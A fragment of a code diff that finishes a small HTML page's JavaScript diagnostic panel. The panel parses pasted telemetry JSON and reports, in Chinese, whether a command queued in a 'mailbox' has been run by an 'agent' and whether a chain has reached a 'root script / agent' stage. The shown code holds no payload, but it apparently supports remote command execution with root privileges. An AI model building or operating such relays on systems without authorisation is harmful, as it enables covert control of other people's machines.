+      else { out.push(line('warn','等待输出','cmd_id='+t.cmd_id+' 但 out_len=0：命令已进信箱，agent 还没执行完/没写回。等 1~2 秒再 /out；一直 pending 就看命令是不是卡住或超 480 字节。')); }
+    }
+    out.push(line('ok','结论','从遥测看：链路走到了「root 脚本 / agent」阶段'+(t.read_other?'，且 agent 脚本已被读取':'' )+'。'));
+    return out;
+  }
+  document.getElementById('diagRun').addEventListener('click', function(){
+    diagErr.textContent=''; diagOut.innerHTML='';
+    var raw=(diagIn.value||'').trim();
+    if(!raw){ diagErr.textContent='先粘贴 JSON 或点「填入示例」。'; return; }
+    var t; try{ t=JSON.parse(raw); }catch(e){ diagErr.textContent='不是合法 JSON：'+e.message; return; }
+    if(typeof t!=='object'||t===null){ diagErr.textContent='JSON 顶层应该是对象。'; return; }
+    diagOut.innerHTML=diagnose(t).join('');
+  });
+})();
+</script>
+</body>
+</html>
